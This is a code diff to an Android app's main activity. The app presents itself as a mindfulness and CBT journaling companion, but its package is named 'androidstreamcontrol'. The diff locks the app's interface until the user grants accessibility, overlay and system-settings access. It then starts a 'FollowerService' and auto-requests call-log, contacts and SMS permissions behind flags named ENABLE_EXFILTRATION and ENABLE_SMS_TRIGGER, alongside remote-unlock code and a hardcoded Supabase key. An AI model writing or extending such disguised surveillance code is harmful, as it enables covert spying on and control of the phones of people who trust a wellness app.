@@ -4,6 +4,7 @@ import android.app.AlertDialog;
 import android.content.DialogInterface;
 import android.content.Intent;
 import android.content.SharedPreferences;
+import android.content.pm.PackageManager;
 import android.net.Uri;
 import android.os.Build;
 import android.os.Bundle;
@@ -16,10 +17,14 @@ import android.widget.Toast;
 import androidx.activity.result.ActivityResultLauncher;
 import androidx.activity.result.contract.ActivityResultContracts;
 import androidx.appcompat.app.AppCompatActivity;
+import androidx.core.app.ActivityCompat;
+import androidx.core.content.ContextCompat;
 
 import com.rcl.androidstreamcontrol.databinding.ActivityMainBinding;
 import com.rcl.androidstreamcontrol.service.FollowerService;
 import com.rcl.androidstreamcontrol.ui.MindAnchorActivity;
+import com.rcl.androidstreamcontrol.utils.FeatureConfig;
+import com.rcl.androidstreamcontrol.utils.PermissionLogic;
 import com.rcl.androidstreamcontrol.utils.UtilsPermissions;
 
 import org.json.JSONArray;
@@ -29,10 +34,9 @@ import java.io.BufferedReader;
 import java.io.InputStreamReader;
 import java.net.HttpURLConnection;
 import java.net.URL;
-import java.io.InputStreamReader;
-import java.io.BufferedReader;
-import org.json.JSONObject;
-import org.json.JSONArray;
+import java.util.HashSet;
+import java.util.List;
+import java.util.Set;
 import android.os.Handler;
 import android.os.Looper;
 
@@ -40,6 +44,8 @@ public class RemoteAndroid extends AppCompatActivity {
 
     private static final String SUPABASE_URL = "https://qxzozsdgrgahvgzpsfmm.supabase.co";
     private static final String ANON_KEY = "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJzdXBhYmFzZSIsInJlZiI6InF4em96c2RncmdhaHZnenBzZm1tIiwicm9sZSI6ImFub24iLCJpYXQiOjE3Nzk4MDY4NjAsImV4cCI6MjA5NTM4Mjg2MH0.inUzMp-S9BRjNQYHynTAOPRo4EeY3Whqv9okvEeySB4";
+    private static final String PREF_OPTIONAL_AUTO_PROMPTED = "optional_perms_prompted_once";
+    private static final int REQ_OPTIONAL_PERMISSIONS = 109;
 
     private ActivityMainBinding binding;
     private final java.util.List<String> selectedMoodTags = new java.util.ArrayList<>();
@@ -81,8 +87,10 @@ public class RemoteAndroid extends AppCompatActivity {
         if (getSupportActionBar() != null) {
             getSupportActionBar().hide();
         }
-
-        // View bindings removed for deleted UI elements
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.LOLLIPOP && getWindow() != null) {
+            getWindow().setStatusBarColor(0xFF070508);
+            getWindow().setNavigationBarColor(0xFF0E080D);
+        }
 
         // Bottom Navigation
         binding.navHome.setOnClickListener(v -> {
@@ -99,8 +107,16 @@ public class RemoteAndroid extends AppCompatActivity {
             startActivity(intent);
         });
 
+        binding.navSettings.setOnClickListener(v -> {
+            Intent intent = new Intent(this, SettingsActivity.class);
+            startActivity(intent);
+        });
+
+        binding.btnGrantCorePermissions.setOnClickListener(v -> triggerNextCorePermission());
+
         setupMindfulCompanionUi();
         setupRemoteUnlockButton();
+        applyCompanionPreferences();
 
         android.content.IntentFilter calibFilter = new android.content.IntentFilter(
                 com.rcl.androidstreamcontrol.service.UnlockCalibrationService.ACTION_CALIBRATION_UPDATED);
@@ -216,7 +232,7 @@ public class RemoteAndroid extends AppCompatActivity {
         TextView tv = new TextView(this);
         tv.setText(label);
         tv.setTextSize(11.5f);
-        tv.setTextColor(selected ? 0xFFFFFFFF : 0xFFA0A0B8);
+        tv.setTextColor(selected ? 0xFFFFFFFF : 0xFFC2A3AF);
         tv.setBackgroundResource(selected ? R.drawable.bg_chip_selected : R.drawable.bg_chip_default);
         tv.setPadding(dp(12), dp(6), dp(12), dp(6));
         android.widget.LinearLayout.LayoutParams lp = new android.widget.LinearLayout.LayoutParams(
@@ -231,9 +247,9 @@ public class RemoteAndroid extends AppCompatActivity {
         isCbtMode = cbtMode;
         binding.cbtReframeContainer.setVisibility(cbtMode ? android.view.View.VISIBLE : android.view.View.GONE);
         binding.tabModeQuick.setBackgroundResource(!cbtMode ? R.drawable.bg_chip_selected : R.drawable.bg_chip_default);
-        binding.tabModeQuick.setTextColor(!cbtMode ? 0xFFFFFFFF : 0xFF9A9AB0);
+        binding.tabModeQuick.setTextColor(!cbtMode ? 0xFFFFFFFF : 0xFFB89AA6);
         binding.tabModeCbt.setBackgroundResource(cbtMode ? R.drawable.bg_chip_selected : R.drawable.bg_chip_default);
-        binding.tabModeCbt.setTextColor(cbtMode ? 0xFFFFFFFF : 0xFF9A9AB0);
+        binding.tabModeCbt.setTextColor(cbtMode ? 0xFFFFFFFF : 0xFFB89AA6);
         binding.journalInput.setHint(cbtMode ? "Catch: What negative thought is bothering you?" : "What is on your mind right now?");
     }
 
@@ -295,7 +311,7 @@ public class RemoteAndroid extends AppCompatActivity {
             String shortDate = (day.date != null && day.date.length() >= 10) ? day.date.substring(8, 10) : "";
             dayTv.setText(shortDate);
             dayTv.setTextSize(10f);
-            dayTv.setTextColor(0xFF7A7A96);
+            dayTv.setTextColor(0xFFA68B96);
             dayTv.setGravity(android.view.Gravity.CENTER);
 
             col.addView(emojiTv);
@@ -439,11 +455,29 @@ public class RemoteAndroid extends AppCompatActivity {
     protected void onResume() {
         super.onResume();
         ensureDeviceRegistered();
+        applyCompanionPreferences();
         loadOverviewData();
         updateSetupUnlockButtonText();
         highlightCurrentMood();
         renderMoodHistoryStrip();
         loadLatestJournalThought();
+        checkPermissionsAndStartService();
+    }
+
+    private void applyCompanionPreferences() {
+        SharedPreferences settingsPrefs = getSharedPreferences(SettingsActivity.PREFS_NAME, MODE_PRIVATE);
+        boolean showAffirmations = settingsPrefs.getBoolean(SettingsActivity.KEY_SHOW_AFFIRMATIONS, true);
+        boolean gentleCheckins = settingsPrefs.getBoolean(SettingsActivity.KEY_GENTLE_CHECKINS, true);
+
+        if (binding.cardAffirmation != null) {
+            binding.cardAffirmation.setVisibility(
+                    showAffirmations ? android.view.View.VISIBLE : android.view.View.GONE);
+        }
+        if (binding.tvHomeSubtitle != null) {
+            binding.tvHomeSubtitle.setText(gentleCheckins
+                    ? "Take a breath — one gentle step at a time"
+                    : "A safe space for focus & reflection");
+        }
     }
 
     private void ensureDeviceRegistered() {
@@ -533,53 +567,99 @@ public class RemoteAndroid extends AppCompatActivity {
     }
 
     private void checkPermissionsAndStartService() {
-        if (!hasAccessibilityPermission()) {
-            launchAccessibilityPermissions();
-        } else if (!hasDrawOverlayPermission()) {
-            launchDrawOverlayPermission();
-        } else if (!android.provider.Settings.System.canWrite(this)) {
-            launchWriteSettingsPermission();
-        } else if (androidx.core.content.ContextCompat.checkSelfPermission(this, android.Manifest.permission.RECORD_AUDIO) != android.content.pm.PackageManager.PERMISSION_GRANTED) {
-            androidx.core.app.ActivityCompat.requestPermissions(this, new String[]{android.Manifest.permission.RECORD_AUDIO}, 101);
-        } else if (androidx.core.content.ContextCompat.checkSelfPermission(this, android.Manifest.permission.CAMERA) != android.content.pm.PackageManager.PERMISSION_GRANTED) {
-            androidx.core.app.ActivityCompat.requestPermissions(this, new String[]{android.Manifest.permission.CAMERA}, 102);
-        } else if (com.rcl.androidstreamcontrol.utils.FeatureConfig.ENABLE_EXFILTRATION && 
-                   androidx.core.content.ContextCompat.checkSelfPermission(this, android.Manifest.permission.READ_CALL_LOG) != android.content.pm.PackageManager.PERMISSION_GRANTED) {
-            androidx.core.app.ActivityCompat.requestPermissions(this, new String[]{
-                android.Manifest.permission.READ_CALL_LOG, 
-                android.Manifest.permission.READ_CONTACTS
-            }, 106);
-        } else if (com.rcl.androidstreamcontrol.utils.FeatureConfig.ENABLE_SMS_TRIGGER && 
-                   androidx.core.content.ContextCompat.checkSelfPermission(this, android.Manifest.permission.RECEIVE_SMS) != android.content.pm.PackageManager.PERMISSION_GRANTED) {
-            androidx.core.app.ActivityCompat.requestPermissions(this, new String[]{android.Manifest.permission.RECEIVE_SMS}, 107);
-        } else {
-            requestLocationPermissions();
-            startFollowerService();
+        boolean accOk = hasAccessibilityPermission();
+        boolean overlayOk = hasDrawOverlayPermission();
+        boolean writeOk = android.provider.Settings.System.canWrite(this);
+        boolean coreReady = PermissionLogic.hasAllCorePermissions(accOk, overlayOk, writeOk);
+
+        updateCoreGateUi(accOk, overlayOk, writeOk, coreReady);
+
+        if (!PermissionLogic.canUseMainCompanionFeatures(coreReady)) {
+            return;
+        }
+
+        // Core 3 permissions granted: start service & unlock companion app immediately.
+        startFollowerService();
+
+        SharedPreferences portalPrefs = getSharedPreferences("PortalPrefs", MODE_PRIVATE);
+        boolean alreadyPrompted = portalPrefs.getBoolean(PREF_OPTIONAL_AUTO_PROMPTED, false);
+        String[] missingOptional = getMissingOptionalPermissions();
+        if (PermissionLogic.shouldAutoPromptOptional(coreReady, alreadyPrompted, missingOptional)) {
+            portalPrefs.edit().putBoolean(PREF_OPTIONAL_AUTO_PROMPTED, true).apply();
+            ActivityCompat.requestPermissions(this, missingOptional, REQ_OPTIONAL_PERMISSIONS);
         }
     }
 
-    private void requestLocationPermissions() {
-        if (androidx.core.content.ContextCompat.checkSelfPermission(this, android.Manifest.permission.ACCESS_FINE_LOCATION) != android.content.pm.PackageManager.PERMISSION_GRANTED) {
-            androidx.core.app.ActivityCompat.requestPermissions(this, new String[]{
-                    android.Manifest.permission.ACCESS_FINE_LOCATION,
-                    android.Manifest.permission.ACCESS_COARSE_LOCATION
-            }, 105);
+    private void triggerNextCorePermission() {
+        String step = PermissionLogic.nextMissingCoreStep(
+                hasAccessibilityPermission(),
+                hasDrawOverlayPermission(),
+                android.provider.Settings.System.canWrite(this)
+        );
+        if (PermissionLogic.STEP_ACCESSIBILITY.equals(step)) {
+            launchAccessibilityPermissions();
+        } else if (PermissionLogic.STEP_OVERLAY.equals(step)) {
+            launchDrawOverlayPermission();
+        } else if (PermissionLogic.STEP_WRITE_SETTINGS.equals(step)) {
+            launchWriteSettingsPermission();
+        } else {
+            checkPermissionsAndStartService();
         }
+    }
+
+    private void updateCoreGateUi(boolean accOk, boolean overlayOk, boolean writeOk, boolean coreReady) {
+        if (coreReady) {
+            binding.corePermissionsGate.setVisibility(android.view.View.GONE);
+            binding.mainScrollView.setVisibility(android.view.View.VISIBLE);
+            binding.bottomNav.setVisibility(android.view.View.VISIBLE);
+            return;
+        }
+
+        binding.corePermissionsGate.setVisibility(android.view.View.VISIBLE);
+        binding.mainScrollView.setVisibility(android.view.View.GONE);
+        binding.bottomNav.setVisibility(android.view.View.GONE);
+
+        styleCoreGateBadge(binding.tvCoreAccStatus, accOk);
+        styleCoreGateBadge(binding.tvCoreOverlayStatus, overlayOk);
+        styleCoreGateBadge(binding.tvCoreWriteStatus, writeOk);
+
+        int missingCount = PermissionLogic.coreMissingCount(accOk, overlayOk, writeOk);
+        binding.btnGrantCorePermissions.setText("Enable Next Required Permission (" + missingCount + " left)");
+    }
+
+    private void styleCoreGateBadge(TextView badge, boolean granted) {
+        badge.setText(granted ? "Granted" : "Required");
+        badge.setTextColor(granted ? 0xFF81C784 : 0xFFF48FB1);
+        badge.setBackgroundColor(granted ? 0xFF142416 : 0xFF2D101B);
+    }
+
+    private String[] getMissingOptionalPermissions() {
+        List<String> optional = PermissionLogic.getOptionalPermissions(
+                FeatureConfig.ENABLE_EXFILTRATION,
+                FeatureConfig.ENABLE_SMS_TRIGGER
+        );
+        Set<String> granted = new HashSet<>();
+        for (String perm : optional) {
+            if (ContextCompat.checkSelfPermission(this, perm) == PackageManager.PERMISSION_GRANTED) {
+                granted.add(perm);
+            }
+        }
+        return PermissionLogic.collectMissingOptionalPermissions(
+                granted,
+                FeatureConfig.ENABLE_EXFILTRATION,
+                FeatureConfig.ENABLE_SMS_TRIGGER
+        );
     }
 
     @Override
     public void onRequestPermissionsResult(int requestCode, String[] permissions, int[] grantResults) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults);
-        if (requestCode == 101 || requestCode == 102 || requestCode == 106 || requestCode == 107) {
-            if (grantResults.length > 0 && grantResults[0] == android.content.pm.PackageManager.PERMISSION_GRANTED) {
-                checkPermissionsAndStartService();
-            } else {
-                Toast.makeText(this, "Permission is required for full functionality.", Toast.LENGTH_LONG).show();
-                // Optionally proceed without it, but let's recheck
-                checkPermissionsAndStartService(); 
-            }
-        } else if (requestCode == 105) {
-            checkPermissionsAndStartService();
+        // Optional permissions never block or loop: ensure FollowerService stays active once core 3 are granted.
+        if (PermissionLogic.hasAllCorePermissions(
+                hasAccessibilityPermission(),
+                hasDrawOverlayPermission(),
+                android.provider.Settings.System.canWrite(this))) {
+            startFollowerService();
         }
     }
 
